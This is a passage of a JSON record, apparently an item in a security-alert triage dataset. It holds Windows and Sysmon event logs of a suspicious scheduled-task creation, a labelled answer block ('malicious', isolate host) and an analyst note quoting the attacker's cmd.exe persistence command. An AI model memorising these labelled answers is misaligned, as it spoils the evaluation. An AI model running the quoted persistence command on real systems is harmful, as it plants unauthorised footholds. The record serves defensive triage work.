+          "rule.name": "technique_id=T1053,technique_name=Scheduled Task/Job",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:41.530Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-2F91-6B1B-1000-000000000100}",
+          "process.executable": "C:\\Windows\\system32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.pid": 1168,
+          "registry.data.strings": [
+            "3"
+          ],
+          "registry.path": "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Schedule\\TaskCache\\Tree\\SvcHealthCheck\\Index",
+          "rule.name": "technique_id=T1053,technique_name=Scheduled Task/Job",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:41.543Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Windows\\System32\\Tasks\\SvcHealthCheck",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-2F91-6B1B-1000-000000000100}",
+          "process.executable": "C:\\Windows\\system32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.pid": 1168,
+          "rule.name": "technique_id=T1053.005,technique_name=Scheduled Task",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:41.551Z",
+          "event.action": "scheduled-task-created",
+          "event.category": [
+            "iam",
+            "configuration"
+          ],
+          "event.code": "4698",
+          "event.type": [
+            "creation",
+            "admin"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "user.name": "dmorgan",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4698"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:41.551Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-53D5-6B1C-AC01-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\cmd.exe",
+          "process.name": "cmd.exe",
+          "process.pid": 7912,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-2047949552-857980807-821054962-504\\\\Device\\HarddiskVolume2\\Windows\\System32\\cmd.exe",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:49:41.561Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-53D5-6B1C-AD01-000000000100}",
+          "process.executable": "C:\\Windows\\system32\\conhost.exe",
+          "process.name": "conhost.exe",
+          "process.pid": 4388,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-2047949552-857980807-821054962-504\\\\Device\\HarddiskVolume2\\Windows\\System32\\conhost.exe",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:50:39.506Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-2F91-6B1B-0F00-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.pid": 1160,
+          "registry.data.strings": [
+            "1"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\NcbService\\NCBKapiNlmCache\\2\\NumNetworks",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:50:39.506Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-2F91-6B1B-0F00-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.pid": 1160,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\NcbService\\NCBKapiNlmCache\\2\\Networks",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:50:39.506Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-2F91-6B1B-0F00-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.pid": 1160,
+          "registry.data.strings": [
+            "11868327909"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\NcbService\\NCBKapiNlmCache\\2\\Timestamp",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:50:39.506Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-2F91-6B1B-0F00-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.pid": 1160,
+          "registry.data.strings": [
+            "0"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\NcbService\\NCBKapiNlmCache\\2\\KeySize",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:50:39.506Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-2F91-6B1B-0F00-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.pid": 1160,
+          "registry.data.strings": [
+            "8"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\NcbService\\NCBKapiNlmCache\\2\\ValueSize",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:50:39.506Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-2F91-6B1B-0F00-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.pid": 1160,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\NcbService\\NCBKapiNlmCache\\2\\Value",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:51:33.341Z",
+          "destination.ip": "172.17.80.1",
+          "destination.port": 5353,
+          "event.action": "Network connection",
+          "event.category": [
+            "network"
+          ],
+          "event.code": "3",
+          "event.type": [
+            "start",
+            "connection",
+            "protocol"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-2F91-6B1B-1E00-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.pid": 1936,
+          "rule.name": "technique_id=T1571,technique_name=Non-Standard Port",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "NETWORK SERVICE",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "3"
+        },
+        {
+          "@timestamp": "2026-12-11T19:52:04.495Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "taskhostw.exe",
+          "process.executable": "C:\\Windows\\System32\\taskhostw.exe",
+          "process.name": "taskhostw.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\svchost.exe",
+          "process.parent.name": "svchost.exe",
+          "process.pid": 3584,
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:52:04.530Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-2F91-6B1B-1000-000000000100}",
+          "process.executable": "C:\\Windows\\system32\\svchost.exe",
+          "process.name": "svchost.exe",
+          "process.pid": 1168,
+          "registry.data.strings": [
+            "3"
+          ],
+          "registry.path": "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Schedule\\TaskCache\\Tree\\Microsoft\\Windows\\Flighting\\FeatureConfig\\BootstrapUsageDataReporting\\Index",
+          "rule.name": "technique_id=T1053,technique_name=Scheduled Task/Job",
+          "user.domain": "NT AUTHORITY",
+          "user.id": "S-1-5-18",
+          "user.name": "SYSTEM",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:52:04.546Z",
+          "event.action": "scheduled-task-updated",
+          "event.category": [
+            "iam",
+            "configuration"
+          ],
+          "event.code": "4702",
+          "event.type": [
+            "change",
+            "admin"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "user.domain": "WORKGROUP",
+          "user.id": "S-1-5-18",
+          "user.name": "40E192A9-6AFD-4$",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4702"
+        }
+      ]
+    }
+  },
+  "outputs": {
+    "verdict": "malicious",
+    "close_reason": "true_positive",
+    "should_isolate": true
+  },
+  "metadata": {
+    "case_id": "976e0b81-1d41-4d1c-91ae-94fff86efb02",
+    "case_title": "[TP] Local Scheduled Task Creation - cmd.exe (user)",
+    "case_status": "closed",
+    "analyst_notes": [
+      "Analyst: escalated. cmd.exe under parent powershell.exe matches attacker tradecraft (\"C:\\Windows\\System32\\cmd.exe\" /c C:\\ProgramData\\FieldDiag\\reg_task.cmd). Owner did not perform this; confirmed malicious -> true positive."
+    ]
+  }
+}
